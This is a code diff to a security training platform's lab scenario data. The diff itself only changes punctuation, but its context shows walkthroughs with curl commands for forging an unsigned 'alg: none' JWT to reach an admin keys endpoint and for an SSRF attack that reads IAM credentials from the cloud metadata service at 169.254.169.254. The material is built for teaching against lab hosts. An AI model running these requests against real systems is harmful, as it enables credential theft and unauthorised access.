@@ -41,11 +41,11 @@ export const API_SECURITY_SCENARIOS: WebLabScenario[] = [
     },
     narrative: `> **Valkyrie:** "Gateway Token Service issues JSON Web Tokens to partner apps. The verification middleware reads the algorithm from the token header and hands it to the library. That is the flaw: the *attacker* chooses which algorithm the server will trust."
 
-A JWT is three base64url segments — header, payload, signature — separated by dots. The algorithm in the header tells the verifier how the signature was produced. If the library accepts the special algorithm **\`none\`**, the signature segment is ignored entirely, and anyone can write any claims they like.
+A JWT is three base64url segments: header, payload, signature, separated by dots. The algorithm in the header tells the verifier how the signature was produced. If the library accepts the special algorithm **\`none\`**, the signature segment is ignored entirely, and anyone can write any claims they like.
 
 ## Why This Keeps Happening
 
-Developers decode the token, read \`role\`, and trust it — forgetting that the payload is attacker-controlled until the signature is positively verified against a **pinned** algorithm and a secret the attacker does not know. "Decode" is not "verify".
+Developers decode the token, read \`role\`, and trust it, forgetting that the payload is attacker-controlled until the signature is positively verified against a **pinned** algorithm and a secret the attacker does not know. "Decode" is not "verify".
 
 ## Attack Flow
 
@@ -61,7 +61,7 @@ echo "$TOKEN" | cut -d. -f1,2 | tr '.' '\\n' | base64 -d 2>/dev/null; echo`,
         output: `{"alg":"HS256","typ":"JWT"}
 {"sub":"42","role":"user"}`,
         explanation:
-          'The header advertises HS256 and the payload carries a `role` claim. Both are fully readable — base64url is encoding, not encryption. The signature is what is supposed to stop you from editing the payload.',
+          'The header advertises HS256 and the payload carries a `role` claim. Both are fully readable: base64url is encoding, not encryption. The signature is what is supposed to stop you from editing the payload.',
         quiz: [
           {
             id: 'api-jwt-1-q0',
@@ -112,7 +112,7 @@ PY`,
         instruction: 'Call the admin endpoint with the forged token.',
         command: `curl -s -H "Authorization: Bearer $FORGED" \\
   'http://lab-api-security:3000/api/admin/keys'`,
-        output: `{ "keys": [ { "id": "k-01", "value": "<redacted — returned by the live lab>" } ] }`,
+        output: `{ "keys": [ { "id": "k-01", "value": "<redacted, returned by the live lab>" } ] }`,
         explanation:
           'The server accepts the unsigned token and returns the admin key set, which contains the lab flag. The live container returns the real value; it is redacted here so no flag ships in the client. Submit the flag below.',
       },
@@ -122,7 +122,7 @@ PY`,
     id: 'api-ssrf-1',
     name: 'Avatarly Image Proxy',
     description:
-      'An image-fetch endpoint accepts a URL from the user and retrieves it server-side. Point it at the internal metadata service and read cloud credentials — classic SSRF.',
+      'An image-fetch endpoint accepts a URL from the user and retrieves it server-side. Point it at the internal metadata service and read cloud credentials: classic SSRF.',
     module: 'QOSE-M05',
     category: 'api-security',
     technique: 'SSRF',
@@ -137,7 +137,7 @@ PY`,
       'Read the metadata service and capture the flag',
     ],
     hints: [
-      'The endpoint is meant to fetch images from the public internet — you are the one supplying the URL.',
+      'The endpoint is meant to fetch images from the public internet: you are the one supplying the URL.',
       'The proxy runs inside the network where the internal metadata service lives.',
       'Try the cloud metadata address 169.254.169.254 and request the credentials path.',
     ],
@@ -149,7 +149,7 @@ PY`,
     },
     narrative: `> **Valkyrie:** "Avatarly lets users paste an image URL and the server fetches it for them. Elena Vos called it a convenience feature. To us it is a proxy into the internal network: the request originates from the server, not from the user, so the server's own network position becomes our position."
 
-**SSRF** — server-side request forgery — is what happens when a server fetches a URL on the attacker's behalf. The danger is not the fetch itself; it is that the server can reach things the attacker cannot: localhost services, internal admin panels, and cloud **metadata endpoints** that hand out credentials.
+**SSRF**: server-side request forgery, is what happens when a server fetches a URL on the attacker's behalf. The danger is not the fetch itself; it is that the server can reach things the attacker cannot: localhost services, internal admin panels, and cloud **metadata endpoints** that hand out credentials.
 
 ## Why Metadata Endpoints Are the Payoff
 
@@ -169,7 +169,7 @@ Work the technique against the live lab and submit the flag from the metadata re
   -d '{"url":"http://169.254.169.254/latest/meta-data/"}'`,
         output: `{ "status": "ok", "body": "ami-id\\nami-launch-index\\niam/\\n..." }`,
         explanation:
-          'The proxy returned the metadata service index. The request was made by the server, so it succeeded even though the metadata address is unreachable from the public internet — this is the core of SSRF.',
+          'The proxy returned the metadata service index. The request was made by the server, so it succeeded even though the metadata address is unreachable from the public internet: this is the core of SSRF.',
         quiz: [
           {
             id: 'api-ssrf-1-q0',
@@ -194,7 +194,7 @@ Work the technique against the live lab and submit the flag from the metadata re
   -d '{"url":"http://169.254.169.254/latest/meta-data/iam/security-credentials/"}'`,
         output: `{ "status": "ok", "body": "avatarly-proxy-role" }`,
         explanation:
-          'The metadata service names the IAM role attached to the instance. The next request for that role returns temporary access keys — a direct path to cloud compromise.',
+          'The metadata service names the IAM role attached to the instance. The next request for that role returns temporary access keys: a direct path to cloud compromise.',
         quiz: [
           {
             id: 'api-ssrf-1-q1',
@@ -217,7 +217,7 @@ Work the technique against the live lab and submit the flag from the metadata re
         command: `curl -s -X POST 'http://lab-api-security:3000/api/fetch-image' \\
   -H 'Content-Type: application/json' \\
   -d '{"url":"http://169.254.169.254/latest/meta-data/iam/security-credentials/avatarly-proxy-role"}'`,
-        output: `{ "status": "ok", "body": "{ \\"Code\\": \\"Success\\", \\"Note\\": \\"<redacted — returned by the live lab>\\" }" }`,
+        output: `{ "status": "ok", "body": "{ \\"Code\\": \\"Success\\", \\"Note\\": \\"<redacted, returned by the live lab>\\" }" }`,
         explanation:
           'The credentials document carries the lab flag in its `Note` field. The live container returns the real value; it is redacted here so no flag lives in the frontend. Submit it below to finish the scenario.',
       },
